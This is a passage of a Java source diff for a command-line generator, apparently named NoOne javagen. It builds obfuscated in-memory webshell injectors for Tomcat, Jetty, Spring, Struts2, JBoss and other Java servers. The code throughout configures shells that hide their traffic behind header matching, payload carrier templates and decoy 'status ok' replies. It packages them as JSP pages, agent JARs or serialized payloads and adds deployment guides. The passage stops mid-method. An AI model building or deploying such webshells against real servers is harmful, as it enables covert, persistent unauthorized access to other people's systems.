@@ -1,0 +1,1257 @@
+package com.noone.javagen;
+
+import com.google.gson.Gson;
+import com.google.gson.GsonBuilder;
+import com.reajason.javaweb.memshell.MemShellGenerator;
+import com.reajason.javaweb.memshell.MemShellResult;
+import com.reajason.javaweb.memshell.PackerRegistry;
+import com.reajason.javaweb.memshell.ShellType;
+import com.reajason.javaweb.memshell.config.InjectorConfig;
+import com.reajason.javaweb.memshell.config.ObfuscationConfig;
+import com.reajason.javaweb.memshell.config.ObfuscationScope;
+import com.reajason.javaweb.memshell.config.ShellConfig;
+import com.reajason.javaweb.packer.JarPacker;
+import com.reajason.javaweb.packer.Packer;
+import com.reajason.javaweb.packer.PackerCategory;
+import com.reajason.javaweb.packer.PackerSupport;
+import com.reajason.javaweb.packer.Packers;
+
+import java.io.ByteArrayOutputStream;
+import java.io.InputStream;
+import java.nio.charset.StandardCharsets;
+import java.security.MessageDigest;
+import java.util.Base64;
+import java.util.ArrayList;
+import java.util.Collections;
+import java.util.List;
+import java.util.Map;
+import java.util.Locale;
+import java.util.regex.Matcher;
+import java.util.regex.Pattern;
+
+public class Main {
+
+    private static final String SCHEMA_VERSION = "noone.javagen.v1";
+    private static final String CONNECTOR_RESOURCE = "/META-INF/noone/NoOneConnector.class";
+    private static final String CONNECTOR_SHA256_RESOURCE = "/META-INF/noone/connector.sha256";
+    private static final Gson GSON = new GsonBuilder().disableHtmlEscaping().create();
+    private static final Pattern PSK_FIELD_PATTERN = Pattern.compile("(\"psk_hex\"\\s*:\\s*\")([^\"\\r\\n]*)");
+    private static final Pattern HEX64_PATTERN = Pattern.compile("(?<![0-9a-fA-F])[0-9a-fA-F]{64}(?![0-9a-fA-F])");
+
+    public static void main(String[] args) {
+        // Disable external plugin directory scanning in memshell-party
+        System.setProperty("memshell.plugins.dir", "/nonexistent-noone-disabled");
+        if (args.length > 0 && "--list-packers".equals(args[0])) {
+            try {
+                System.out.println(GSON.toJson(packerCatalog()));
+            } catch (Throwable t) {
+                String msg = t.getMessage() != null ? t.getMessage() : t.getClass().getSimpleName();
+                fail(msg);
+            }
+            return;
+        }
+        if (args.length > 0 && "--list-servers".equals(args[0])) {
+            try {
+                System.out.println(GSON.toJson(serverCatalog()));
+            } catch (Throwable t) {
+                String msg = t.getMessage() != null ? t.getMessage() : t.getClass().getSimpleName();
+                fail(msg);
+            }
+            return;
+        }
+        String inputJson = null;
+        String pskHex = null;
+        try {
+            byte[] inputBytes = readAll(System.in, 1024 * 1024);
+            inputJson = new String(inputBytes, StandardCharsets.UTF_8).trim();
+            if (inputJson.isEmpty()) {
+                fail("empty stdin request");
+                return;
+            }
+            CliRequest req = GSON.fromJson(inputJson, CliRequest.class);
+            if (req != null && req.pskHex != null) {
+                pskHex = req.pskHex;
+            }
+            CliResponse resp = generate(req);
+            System.out.println(GSON.toJson(resp));
+        } catch (Throwable t) {
+            String msg = t.getMessage() != null ? t.getMessage() : t.getClass().getSimpleName();
+            fail(redactSecrets(msg, pskHex, inputJson));
+        }
+    }
+
+    public static CliResponse generate(CliRequest req) throws Exception {
+        if (req == null) {
+            throw new IllegalArgumentException("request must not be null");
+        }
+        if (!SCHEMA_VERSION.equals(req.schemaVersion)) {
+            throw new IllegalArgumentException("unsupported schema_version: " + req.schemaVersion);
+        }
+        if (req.pskHex == null || !req.pskHex.matches("^[0-9a-fA-F]{64}$")) {
+            throw new IllegalArgumentException("invalid psk_hex: must be 64 hex chars");
+        }
+        validateCapabilityCombination(req);
+        if (req.trafficProfile != null && (req.trafficProfile.hash == null || req.trafficProfile.hash.trim().isEmpty())) {
+            throw new IllegalArgumentException("traffic_profile.hash is required");
+        }
+        if (req.trafficProfile != null) {
+            validateTrafficProfile(req.trafficProfile, req.component, req.trafficMatch);
+        }
+        validateGenerationOptions(req);
+
+        String packer = normalizePacker(req.packer);
+        Packer packerImplementation = "class".equals(packer)
+                ? null
+                : PackerRegistry.getInstance().get(packer);
+
+        byte[] connectorBytes = loadConnectorBytes();
+        String connectorSha = sha256Hex(connectorBytes);
+        String expectedConnectorSha = loadConnectorSha256();
+        if (expectedConnectorSha == null || expectedConnectorSha.isEmpty()) {
+            throw new IllegalStateException("missing embedded connector.sha256 resource");
+        }
+        if (!expectedConnectorSha.equalsIgnoreCase(connectorSha)) {
+            throw new IllegalStateException("embedded NoOneConnector.class sha256 mismatch");
+        }
+
+        String server = mapServer(req.container);
+        String componentType = mapComponentType(req.container, req.component);
+        boolean jakarta = componentType.startsWith(ShellType.JAKARTA);
+        int targetJdk = req.targetJdk <= 0 ? (jakarta ? 17 : 8) : req.targetJdk;
+        int targetJreVersion = 44 + targetJdk;
+
+        String urlPattern = normalizeUrlPattern(req.component, req.urlPattern);
+        String baseClassName;
+        if (req.className != null && !req.className.trim().isEmpty()) {
+            String trimmedClass = req.className.trim();
+            if (!trimmedClass.matches("^[A-Za-z_$][A-Za-z0-9_$]*(\\.[A-Za-z_$][A-Za-z0-9_$]*)*$")) {
+                throw new IllegalArgumentException("invalid class_name: must be a valid Java FQCN");
+            }
+            baseClassName = trimmedClass;
+        } else {
+            baseClassName = deterministicClassName(req.container, componentType);
+        }
+        String connectorClassName = baseClassName + "Connector";
+        String injectorClassName = baseClassName + "Injector";
+        if (packerImplementation != null && packerImplementation.requiresSpringExpressionPackage()
+                && !PackerSupport.isSpringExpressionClassName(injectorClassName)) {
+            injectorClassName = packerImplementation.generateSpringExpressionClassName();
+        }
+        String injectorHelperClassName = valueOrEmpty(req.injectorHelperClassName).trim();
+        if (injectorHelperClassName.isEmpty()) injectorHelperClassName = null;
+
+        boolean isStandalone = isStandaloneComponent(req.component);
+        String trafficMode = isStandalone ? "none" : "header";
+        String trafficName = isStandalone ? "" : "User-Agent";
+        String trafficValue = "";
+        String requestMethod = isRawWebSocketComponent(req.component) ? "GET" : "POST";
+        String requestContentType = "";
+        String requestCarrierType = "raw_body";
+        String requestFieldName = "payload";
+        String requestEncoding = "raw";
+        if (req.trafficProfile != null && req.trafficProfile.request != null) {
+            if (req.trafficProfile.request.method != null && !req.trafficProfile.request.method.trim().isEmpty()) {
+                requestMethod = req.trafficProfile.request.method.trim().toUpperCase(Locale.ROOT);
+            }
+            if (req.trafficProfile.request.contentType != null) {
+                requestContentType = req.trafficProfile.request.contentType.trim();
+            }
+            requestEncoding = req.trafficProfile.request.encoding == null ? "raw" : req.trafficProfile.request.encoding.trim();
+            if (req.trafficProfile.request.carrier != null) {
+                requestCarrierType = req.trafficProfile.request.carrier.type == null ? "raw_body" : req.trafficProfile.request.carrier.type.trim();
+                if (req.trafficProfile.request.carrier.fieldName != null && !req.trafficProfile.request.carrier.fieldName.trim().isEmpty()) {
+                    requestFieldName = req.trafficProfile.request.carrier.fieldName.trim();
+                }
+            }
+            // The complete profile rule array is the source of truth. Legacy
+            // TrafficMatch is used only when no profile was supplied.
+        }
+        boolean profileHasNonBodyRules = trafficProfileHasNonBodyMatch(req.trafficProfile);
+        if (req.trafficMatch != null) {
+            trafficMode = req.trafficMatch.mode == null ? "" : req.trafficMatch.mode.trim().toLowerCase(Locale.ROOT);
+            trafficName = req.trafficMatch.name == null ? "" : req.trafficMatch.name.trim();
+            trafficValue = req.trafficMatch.value == null ? "" : req.trafficMatch.value;
+            validateTrafficMatch(req.component, trafficMode, trafficName);
+        } else if (profileHasNonBodyRules) {
+            trafficMode = "none";
+            trafficName = "";
+            trafficValue = "";
+        } else if (!isStandalone) {
+            throw new IllegalArgumentException("traffic_match is required for " + canonicalComponent(req.component));
+        } else {
+            trafficMode = "none";
+            trafficName = "";
+            trafficValue = "";
+        }
+
+        boolean shrink = req.shrink == null || req.shrink.booleanValue();
+        boolean debug = req.debug != null && req.debug.booleanValue();
+        boolean bypassJavaModule = req.byPassJavaModule != null && req.byPassJavaModule.booleanValue();
+        boolean lambdaSuffix = req.lambdaSuffix != null && req.lambdaSuffix.booleanValue();
+        ShellConfig.ShellConfigBuilder shellBuilder = ShellConfig.builder()
+                .server(server)
+                .serverVersion(valueOrEmpty(req.serverVersion).trim())
+                .shellTool("NoOne")
+                .shellType(componentType)
+                .targetJreVersion(targetJreVersion)
+                .shrink(shrink)
+                .debug(debug)
+                .byPassJavaModule(bypassJavaModule)
+                .lambdaSuffix(lambdaSuffix);
+        if (req.obfuscation != null && req.obfuscation.enabled
+                && (packerImplementation == null || !packerImplementation.transportedAsSpelExpression())) {
+            shellBuilder.obfuscation(ObfuscationConfig.enabled());
+            shellBuilder.obfuscationScope(ObfuscationScope.valueOf(valueOrDefault(req.obfuscationScope, "ALL").toUpperCase(Locale.ROOT)));
+        }
+        ShellConfig config = shellBuilder.build();
+
+        InjectorConfig.InjectorConfigBuilder injectorBuilder = InjectorConfig.builder()
+                .shellClassName(connectorClassName)
+                .injectorClassName(injectorClassName)
+                .urlPattern(urlPattern)
+                .staticInitialize(req.staticInitialize != null && req.staticInitialize.booleanValue());
+        if (injectorHelperClassName != null) injectorBuilder.injectorHelperClassName(injectorHelperClassName);
+        InjectorConfig injectorConfig = injectorBuilder.build();
+
+        NoOneConnectorToolConfig toolConfig = new NoOneConnectorToolConfig();
+        toolConfig.setShellClassName(connectorClassName);
+        toolConfig.setPskHex(req.pskHex.toLowerCase(Locale.ROOT));
+        toolConfig.setTrafficMode(trafficMode);
+        toolConfig.setTrafficName(trafficName);
+        toolConfig.setTrafficValue(trafficValue);
+        toolConfig.setRequestMethod(requestMethod);
+        toolConfig.setRequestContentType(requestContentType);
+        toolConfig.setRequestCarrierType(requestCarrierType);
+        toolConfig.setRequestFieldName(requestFieldName);
+        toolConfig.setRequestEncoding(requestEncoding);
+        if (req.trafficProfile != null && req.trafficProfile.request != null) {
+            CliRequest.RequestSpec requestSpec = req.trafficProfile.request;
+            toolConfig.setReqMatchRules(flattenRules(requestSpec.match));
+            if (requestSpec.carrier != null) {
+                String leftAnchor = valueOrEmpty(requestSpec.carrier.leftAnchor);
+                String rightAnchor = valueOrEmpty(requestSpec.carrier.rightAnchor);
+                String template = valueOrEmpty(requestSpec.carrier.template);
+                int payload = template.indexOf("{{payload}}");
+                if (payload >= 0 && leftAnchor.length() == 0 && rightAnchor.length() == 0) {
+                    String leftTemplate = template.substring(0, payload);
+                    String rightTemplate = template.substring(payload + 11);
+                    int leftMarker = leftTemplate.lastIndexOf("}}");
+                    int rightMarker = rightTemplate.indexOf("{{");
+                    leftAnchor = leftMarker >= 0 ? leftTemplate.substring(leftMarker + 2) : leftTemplate;
+                    rightAnchor = rightMarker >= 0 ? rightTemplate.substring(0, rightMarker) : rightTemplate;
+                }
+                toolConfig.setRequestLeftAnchor(leftAnchor);
+                toolConfig.setRequestRightAnchor(rightAnchor);
+                toolConfig.setReqFileName(valueOrEmpty(requestSpec.carrier.fileName));
+                toolConfig.setReqPartContentType(valueOrEmpty(requestSpec.carrier.partContentType));
+                toolConfig.setReqExtraFields(flattenMap(requestSpec.carrier.extraFields));
+            }
+            toolConfig.setReqHeaders(flattenMap(requestSpec.headers));
+            toolConfig.setReqQueryParams(flattenMap(requestSpec.queryParams));
+            toolConfig.setReqCookies(flattenMap(requestSpec.cookies));
+            toolConfig.setMaxEncodedBodyBytes(maxEncodedRequestBytes(requestSpec));
+        }
+        if (req.trafficProfile != null && req.trafficProfile.response != null) {
+            CliRequest.ResponseSpec responseSpec = req.trafficProfile.response;
+            toolConfig.setRespStatus(responseSpec.statusCode <= 0 ? 200 : responseSpec.statusCode);
+            toolConfig.setRespContentType(valueOrDefault(responseSpec.contentType, "application/octet-stream"));
+            toolConfig.setRespHeaders(flattenHeaders(responseSpec.headers));
+            toolConfig.setRespHasCacheControl(hasHeader(responseSpec.headers, "Cache-Control"));
+            if (responseSpec.carrier != null) {
+                toolConfig.setRespCarrierType(valueOrDefault(responseSpec.carrier.type, "raw_body"));
+                toolConfig.setRespCarrierField(valueOrEmpty(responseSpec.carrier.fieldName));
+                String template = valueOrEmpty(responseSpec.carrier.template);
+                int payload = template.indexOf("{{payload}}");
+                if (payload >= 0) {
+                    toolConfig.setRespTemplatePrefix(template.substring(0, payload));
+                    toolConfig.setRespTemplateSuffix(template.substring(payload + 11));
+                }
+                toolConfig.setRespTemplate(template);
+                toolConfig.setRespLeftAnchor(valueOrEmpty(responseSpec.carrier.leftAnchor));
+                toolConfig.setRespRightAnchor(valueOrEmpty(responseSpec.carrier.rightAnchor));
+                toolConfig.setRespFileName(valueOrEmpty(responseSpec.carrier.fileName));
+                toolConfig.setRespPartContentType(valueOrEmpty(responseSpec.carrier.partContentType));
+                toolConfig.setRespExtraFields(flattenMap(responseSpec.carrier.extraFields));
+            }
+            toolConfig.setRespEncoding(valueOrDefault(responseSpec.encoding, "raw"));
+            toolConfig.setFallbackStatus(responseSpec.fallbackStatus <= 0 ? 200 : responseSpec.fallbackStatus);
+            toolConfig.setFallbackContentType(valueOrDefault(responseSpec.fallbackContentType,
+                    valueOrDefault(responseSpec.contentType, "application/json")));
+            toolConfig.setFallbackBody(valueOrDefault(responseSpec.fallbackBody, "{\"status\":\"ok\"}"));
+        }
+        toolConfig.setConnectorBase64(Base64.getEncoder().encodeToString(connectorBytes));
+
+        MemShellResult result = generateConnector(config, injectorConfig, toolConfig);
+
+        CliResponse resp = new CliResponse();
+        resp.connectorSha256 = connectorSha;
+        if (req.trafficProfile != null) {
+            resp.trafficProfileId = valueOrEmpty(req.trafficProfile.id);
+            resp.trafficProfileHash = valueOrEmpty(req.trafficProfile.hash);
+        }
+
+        resp.artifacts.add(buildArtifact(baseClassName, result, packer));
+
+        resp.deployGuide = buildDeployGuide(req, componentType, targetJdk, packer, urlPattern, trafficMode, trafficName, trafficValue, result);
+        resp.rollbackGuide = buildRollbackGuide(req, componentType, packer, result);
+        return resp;
+    }
+
+    public static PackerCatalogResponse packerCatalog() {
+        PackerRegistry registry = PackerRegistry.getInstance();
+        PackerCatalogResponse response = new PackerCatalogResponse();
+        for (PackerCategory category : registry.getTree()) {
+            List<String> children = category.getChildren() == null
+                    ? Collections.<String>emptyList()
+                    : category.getChildren();
+            response.packers.add(new PackerCategoryEntry(category.getName(), children));
+        }
+        return response;
+    }
+
+    public static ServerCatalogResponse serverCatalog() {
+        MemShellGenerator generator = new MemShellGenerator();
+        Map<String, Map<String, List<String>>> catalog = generator.getShellTypeCatalog().asMap();
+        ServerCatalogResponse response = new ServerCatalogResponse();
+        for (String serverName : generator.getSupportedServers()) {
+            com.reajason.javaweb.memshell.server.AbstractServer server = generator.getServer(serverName);
+            if (server == null) {
+                continue;
+            }
+            Map<String, List<String>> tools = catalog.get(serverName);
+            List<String> shellTypes = tools == null ? Collections.<String>emptyList() : tools.get("NoOne");
+            response.servers.add(new ServerCatalogEntry(
+                    serverName,
+                    server.getMinimumTargetJreVersion(),
+                    shellTypes));
+        }
+        return response;
+    }
+
+    private static String normalizePacker(String value) {
+        String packer = valueOrEmpty(value).trim();
+        if (packer.isEmpty()) {
+            return Packers.DefaultBase64;
+        }
+        switch (packer.toLowerCase(Locale.ROOT)) {
+            case "jsp":
+                return Packers.ClassLoaderJSP;
+            case "base64":
+                return Packers.DefaultBase64;
+            case "class":
+                return "class";
+            default:
+                return packer;
+        }
+    }
+
+    private static CliResponse.Artifact buildArtifact(String baseClassName, MemShellResult result,
+                                                      String packer) throws Exception {
+        if ("class".equals(packer)) {
+            byte[] injectorBytes = result.getInjectorBytes();
+            return artifact(
+                    simpleName(result.getInjectorClassName()) + ".class",
+                    "application/java-vm",
+                    "base64",
+                    Base64.getEncoder().encodeToString(injectorBytes),
+                    injectorBytes);
+        }
+
+        Packer implementation = PackerRegistry.getInstance().get(packer);
+        String payload = PackerRegistry.getInstance().pack(packer, result);
+        PackerKind kind = classifyPacker(packer, implementation);
+        String base = simpleName(baseClassName);
+        switch (kind) {
+            case JSP:
+                return textArtifact(base + ".jsp", payload);
+            case JSPX:
+                return textArtifact(base + ".jspx", payload);
+            case BASE64:
+                return textArtifact(base + ".b64.txt", payload);
+            case TEXT:
+                return textArtifact(base + ".txt", payload);
+            case FILELESS:
+                return binaryArtifact(base + "Agent.class", "application/java-vm", payload);
+            case JAR:
+                return binaryArtifact(base + "Payload.jar", "application/java-archive", payload);
+            case AGENT:
+                return binaryArtifact(base + "Agent.jar", "application/java-archive", payload);
+            case SERIALIZED:
+                return binaryArtifact(base + ".serialized.bin", "application/octet-stream", payload);
+            default:
+                throw new IllegalStateException("unsupported artifact kind: " + kind);
+        }
+    }
+
+    private static PackerKind classifyPacker(String packer, Packer implementation) {
+        if (Packers.FilelessAgent.equals(packer)) {
+            return PackerKind.FILELESS;
+        }
+        if (packer.contains("JSP")) {
+            return packer.contains("JSPX") ? PackerKind.JSPX : PackerKind.JSP;
+        }
+        if (Packers.DefaultBase64.equals(packer)
+                || Packers.Base64URLEncoded.equals(packer)
+                || Packers.GzipBase64.equals(packer)) {
+            return PackerKind.BASE64;
+        }
+        if (packer.contains("JavaCommons") || packer.contains("Hessian")) {
+            return PackerKind.SERIALIZED;
+        }
+        if (implementation instanceof JarPacker) {
+            return packer.startsWith("Agent") ? PackerKind.AGENT : PackerKind.JAR;
+        }
+        return PackerKind.TEXT;
+    }
+
+    private static CliResponse.Artifact textArtifact(String filename, String content) throws Exception {
+        byte[] raw = content.getBytes(StandardCharsets.UTF_8);
+        return artifact(filename, "text/plain; charset=utf-8", "utf8", content, raw);
+    }
+
+    private static CliResponse.Artifact binaryArtifact(String filename, String contentType, String content)
+            throws Exception {
+        byte[] raw = Base64.getMimeDecoder().decode(content);
+        return artifact(filename, contentType, "base64", content, raw);
+    }
+
+    private static CliResponse.Artifact artifact(String filename, String contentType, String encoding,
+                                                 String content, byte[] raw) throws Exception {
+        CliResponse.Artifact art = new CliResponse.Artifact();
+        art.filename = filename;
+        art.contentType = contentType;
+        art.encoding = encoding;
+        art.content = content;
+        art.sha256 = sha256Hex(raw);
+        return art;
+    }
+
+    private enum PackerKind {
+        JSP, JSPX, BASE64, TEXT, FILELESS, JAR, AGENT, SERIALIZED
+    }
+
+    public static class PackerCatalogResponse {
+        @com.google.gson.annotations.SerializedName("schema_version")
+        public String schemaVersion = SCHEMA_VERSION;
+
+        public List<PackerCategoryEntry> packers = new ArrayList<>();
+    }
+
+    public static class PackerCategoryEntry {
+        public String name;
+        public List<String> children;
+
+        PackerCategoryEntry(String name, List<String> children) {
+            this.name = name;
+            this.children = children;
+        }
+    }
+
+    public static class ServerCatalogResponse {
+        @com.google.gson.annotations.SerializedName("schema_version")
+        public String schemaVersion = SCHEMA_VERSION;
+
+        public List<ServerCatalogEntry> servers = new ArrayList<>();
+    }
+
+    public static class ServerCatalogEntry {
+        public String name;
+
+        @com.google.gson.annotations.SerializedName("minimum_target_jre_version")
+        public int minimumTargetJreVersion;
+
+        @com.google.gson.annotations.SerializedName("shell_types")
+        public List<String> shellTypes = new ArrayList<>();
+
+        ServerCatalogEntry(String name, int minimumTargetJreVersion, List<String> shellTypes) {
+            this.name = name;
+            this.minimumTargetJreVersion = minimumTargetJreVersion;
+            if (shellTypes != null) {
+                this.shellTypes.addAll(shellTypes);
+            }
+        }
+    }
+
+    public static MemShellResult generateConnector(ShellConfig config, InjectorConfig injectorConfig,
+                                                   NoOneConnectorToolConfig toolConfig) throws Exception {
+        System.setProperty("memshell.plugins.dir", "/nonexistent-noone-disabled");
+        return new MemShellGenerator().generate(config, injectorConfig, toolConfig);
+    }
+
+    private static String mapServer(String container) {
+        if (container == null) {
+            throw new IllegalArgumentException("container is required");
+        }
+        String requested = normalizeServerName(container);
+        MemShellGenerator generator = new MemShellGenerator();
+        for (String serverName : generator.getSupportedServers()) {
+            if (requested.equals(normalizeServerName(serverName))) {
+                return serverName;
+            }
+        }
+        throw new IllegalArgumentException("unsupported container: " + container);
+    }
+
+    private static String normalizeServerName(String value) {
+        String normalized = value.trim().toLowerCase(Locale.ROOT).replaceAll("[^a-z0-9]", "");
+        switch (normalized) {
+            case "springmvc":
+                return "springwebmvc";
+            case "springwebflux":
+                return "springwebflux";
+            case "xxljob":
+            case "xxljobserver":
+                return "xxljob";
+            default:
+                return normalized;
+        }
+    }
+
+    private static String canonicalContainer(String value) {
+        String normalized = valueOrEmpty(value).trim().toLowerCase(Locale.ROOT);
+        String compact = normalized.replace("-", "").replace("_", "").replace(" ", "");
+        if ("springmvc".equals(compact)) return "spring_mvc";
+        if ("springwebflux".equals(compact)) return "spring_webflux";
+        if ("xxljob".equals(compact)) return "xxljob";
+        return normalized;
+    }
+
+    private static String mapComponentType(String container, String component) {
+        if (component == null) {
+            throw new IllegalArgumentException("component is required");
+        }
+        String c = canonicalContainer(container);
+        String comp = canonicalComponent(component);
+        if (!supportsComponent(c, comp)) {
+            throw new IllegalArgumentException("unsupported component " + comp + " for " + c);
+        }
+        switch (comp) {
+            case "filter":
+                if ("spring_mvc".equals(c) || "struts2".equals(c)) {
+                    throw new IllegalArgumentException("filter is not supported on " + c);
+                }
+                return ShellType.FILTER;
+            case "jakarta_filter":
+                if ("spring_mvc".equals(c) || "struts2".equals(c)) {
+                    throw new IllegalArgumentException("jakarta_filter is not supported on " + c);
+                }
+                return ShellType.JAKARTA_FILTER;
+            case "valve":
+                return ShellType.VALVE;
+            case "jakarta_valve":
+                return ShellType.JAKARTA_VALVE;
+            case "listener":
+                if ("spring_mvc".equals(c) || "struts2".equals(c)) {
+                    throw new IllegalArgumentException("listener is not supported on " + c);
+                }
+                return ShellType.LISTENER;
+            case "jakarta_listener":
+                if ("spring_mvc".equals(c) || "struts2".equals(c)) {
+                    throw new IllegalArgumentException("jakarta_listener is not supported on " + c);
+                }
+                return ShellType.JAKARTA_LISTENER;
+            case "servlet":
+                if ("spring_mvc".equals(c) || "struts2".equals(c)) {
+                    throw new IllegalArgumentException("servlet is not supported on " + c);
+                }
+                return ShellType.SERVLET;
+            case "jakarta_servlet":
+                if ("spring_mvc".equals(c) || "struts2".equals(c)) {
+                    throw new IllegalArgumentException("jakarta_servlet is not supported on " + c);
+                }
+                return ShellType.JAKARTA_SERVLET;
+            case "spring_interceptor":
+                if (!"spring_mvc".equals(c)) {
+                    throw new IllegalArgumentException("spring_interceptor is only supported on spring_mvc");
+                }
+                return ShellType.SPRING_WEBMVC_INTERCEPTOR;
+            case "spring_jakarta_interceptor":
+                if (!"spring_mvc".equals(c)) {
+                    throw new IllegalArgumentException("spring_jakarta_interceptor is only supported on spring_mvc");
+                }
+                return ShellType.SPRING_WEBMVC_JAKARTA_INTERCEPTOR;
+            case "spring_controller":
+                if (!"spring_mvc".equals(c)) {
+                    throw new IllegalArgumentException("spring_controller is only supported on spring_mvc");
+                }
+                return ShellType.SPRING_WEBMVC_CONTROLLER_HANDLER;
+            case "spring_jakarta_controller":
+                if (!"spring_mvc".equals(c)) {
+                    throw new IllegalArgumentException("spring_jakarta_controller is only supported on spring_mvc");
+                }
+                return ShellType.SPRING_WEBMVC_JAKARTA_CONTROLLER_HANDLER;
+            case "spring_webflux_filter":
+                if (!"spring_webflux".equals(c)) {
+                    throw new IllegalArgumentException("spring_webflux_filter is only supported on spring_webflux");
+                }
+                return ShellType.SPRING_WEBFLUX_WEB_FILTER;
+            case "spring_webflux_netty_handler":
+            case "xxljob_netty_handler":
+                return ShellType.NETTY_HANDLER;
+            case "spring_webflux_handler_method":
+                if (!"spring_webflux".equals(c)) {
+                    throw new IllegalArgumentException("spring_webflux_handler_method is only supported on spring_webflux");
+                }
+                return ShellType.SPRING_WEBFLUX_HANDLER_METHOD;
+            case "spring_webflux_handler_function":
+                if (!"spring_webflux".equals(c)) {
+                    throw new IllegalArgumentException("spring_webflux_handler_function is only supported on spring_webflux");
+                }
+                return ShellType.SPRING_WEBFLUX_HANDLER_FUNCTION;
+            case "upgrade":
+                if (!"tomcat".equals(c)) {
+                    throw new IllegalArgumentException("upgrade is only supported on tomcat");
+                }
+                return ShellType.UPGRADE;
+            case "customizer":
+                if (!"jetty".equals(c)) {
+                    throw new IllegalArgumentException("customizer is only supported on jetty");
+                }
+                return ShellType.CUSTOMIZER;
+            case "agent_filter_chain":
+                return ShellType.AGENT_FILTER_CHAIN;
+            case "catalina_agent_context_valve":
+                return ShellType.CATALINA_AGENT_CONTEXT_VALVE;
+            case "jetty_agent_handler":
+                if (!"jetty".equals(c)) {
+                    throw new IllegalArgumentException("agent_handler is only supported on jetty");
+                }
+                return ShellType.JETTY_AGENT_HANDLER;
+            case "undertow_agent_servlet_handler":
+                if (!"undertow".equals(c)) {
+                    throw new IllegalArgumentException("agent_servlet_handler is only supported on undertow");
+                }
+                return ShellType.UNDERTOW_AGENT_SERVLET_HANDLER;
+            case "spring_agent_framework_servlet":
+                if (!"spring_mvc".equals(c)) {
+                    throw new IllegalArgumentException("framework_servlet is only supported on spring_mvc");
+                }
+                return ShellType.SPRING_WEBMVC_AGENT_FRAMEWORK_SERVLET;
+            case "struts2_action":
+                if (!"struts2".equals(c)) {
+                    throw new IllegalArgumentException("action is only supported on struts2");
+                }
+                return ShellType.ACTION;
+            case "raw_websocket":
+                return ShellType.RAW_WEBSOCKET;
+            case "jakarta_raw_websocket":
+                return ShellType.JAKARTA_RAW_WEBSOCKET;
+            default:
+                throw new IllegalArgumentException("unsupported component: " + component);
+        }
+    }
+
+    static String canonicalComponent(String component) {
+        String comp = component.trim().toLowerCase(Locale.ROOT);
+        switch (comp) {
+            case "jakartafilter":
+                return "jakarta_filter";
+            case "jakartavalve":
+                return "jakarta_valve";
+            case "jakartalistener":
+                return "jakarta_listener";
+            case "jakartaservlet":
+                return "jakarta_servlet";
+            case "interceptor":
+                return "spring_interceptor";
+            case "jakartainterceptor":
+            case "jakarta_interceptor":
+            case "jakarta_spring_interceptor":
+                return "spring_jakarta_interceptor";
+            case "controller":
+            case "controllerhandler":
+            case "controller_handler":
+                return "spring_controller";
+            case "jakartacontroller":
+            case "jakartacontrollerhandler":
+            case "jakarta_controller":
+            case "jakarta_controller_handler":
+            case "jakarta_spring_controller":
+                return "spring_jakarta_controller";
+            case "webfilter":
+            case "webflux_filter":
+            case "web_filter":
+            case "spring_webflux_web_filter":
+                return "spring_webflux_filter";
+            case "nettyhandler":
+            case "webflux_netty_handler":
+            case "netty_handler":
+                return "spring_webflux_netty_handler";
+            case "handlermethod":
+            case "webflux_handler_method":
+            case "handler_method":
+                return "spring_webflux_handler_method";
+            case "handlerfunction":
+            case "webflux_handler_function":
+            case "handler_function":
+                return "spring_webflux_handler_function";
+            case "xxljob_netty_handler":
+                return "xxljob_netty_handler";
+            case "agentfilterchain":
+            case "filter_chain":
+                return "agent_filter_chain";
+            case "agentcontextvalve":
+            case "context_valve":
+                return "catalina_agent_context_valve";
+            case "agenthandler":
+            case "agent_handler":
+                return "jetty_agent_handler";
+            case "agentservlethandler":
+            case "agent_servlet_handler":
+            case "servlet_handler_agent":
+                return "undertow_agent_servlet_handler";
+            case "agentframeworkservlet":
+            case "framework_servlet":
+                return "spring_agent_framework_servlet";
+            case "action":
+                return "struts2_action";
+            case "rawwebsocket":
+                return "raw_websocket";
+            case "jakartarawwebsocket":
+                return "jakarta_raw_websocket";
+            default:
+                return comp;
+        }
+    }
+
+    private static boolean supportsComponent(String container, String component) {
+        if ("spring_mvc".equals(container)) {
+            return "spring_interceptor".equals(component) || "spring_jakarta_interceptor".equals(component)
+                    || "spring_controller".equals(component) || "spring_jakarta_controller".equals(component)
+                    || "spring_agent_framework_servlet".equals(component);
+        }
+        if ("spring_webflux".equals(container)) {
+            return "spring_webflux_filter".equals(component) || "spring_webflux_netty_handler".equals(component)
+                    || "spring_webflux_handler_method".equals(component)
+                    || "spring_webflux_handler_function".equals(component);
+        }
+        if ("xxljob".equals(container)) {
+            return "xxljob_netty_handler".equals(component);
+        }
+        if ("struts2".equals(container)) {
+            return "struts2_action".equals(component);
+        }
+        if ("tomcat".equals(container)) {
+            return "filter".equals(component) || "jakarta_filter".equals(component)
+                    || "valve".equals(component) || "jakarta_valve".equals(component)
+                    || "listener".equals(component) || "jakarta_listener".equals(component)
+                    || "servlet".equals(component) || "jakarta_servlet".equals(component)
+                    || "upgrade".equals(component) || "agent_filter_chain".equals(component)
+                    || "catalina_agent_context_valve".equals(component)
+                    || "raw_websocket".equals(component) || "jakarta_raw_websocket".equals(component);
+        }
+        if ("jetty".equals(container)) {
+            return "filter".equals(component) || "jakarta_filter".equals(component)
+                    || "listener".equals(component) || "jakarta_listener".equals(component)
+                    || "servlet".equals(component) || "jakarta_servlet".equals(component)
+                    || "customizer".equals(component) || "jetty_agent_handler".equals(component)
+                    || "raw_websocket".equals(component) || "jakarta_raw_websocket".equals(component);
+        }
+        if ("jetty5".equals(container) || "resin2".equals(container)) {
+            return "jetty5".equals(container) && ("filter".equals(component) || "listener".equals(component) || "servlet".equals(component))
+                    || "resin2".equals(container) && ("filter".equals(component) || "servlet".equals(component));
+        }
+        if ("undertow".equals(container)) {
+            return "filter".equals(component) || "jakarta_filter".equals(component)
+                    || "listener".equals(component) || "jakarta_listener".equals(component)
+                    || "servlet".equals(component) || "jakarta_servlet".equals(component)
+                    || "undertow_agent_servlet_handler".equals(component)
+                    || "raw_websocket".equals(component) || "jakarta_raw_websocket".equals(component);
+        }
+        if ("jboss".equals(container)) {
+            return "listener".equals(component) || "filter".equals(component) || "valve".equals(component)
+                    || "agent_filter_chain".equals(component) || "catalina_agent_context_valve".equals(component)
+                    || "raw_websocket".equals(component);
+        }
+        if ("resin".equals(container) || "apusic".equals(container)) {
+            return "resin".equals(container)
+                    ? "listener".equals(component) || "filter".equals(component) || "raw_websocket".equals(component)
+                    || "servlet".equals(component) || "agent_filter_chain".equals(component)
+                    : "listener".equals(component) || "filter".equals(component) || "servlet".equals(component)
+                    || "agent_filter_chain".equals(component) || "raw_websocket".equals(component);
+        }
+        if ("websphere".equals(container)) {
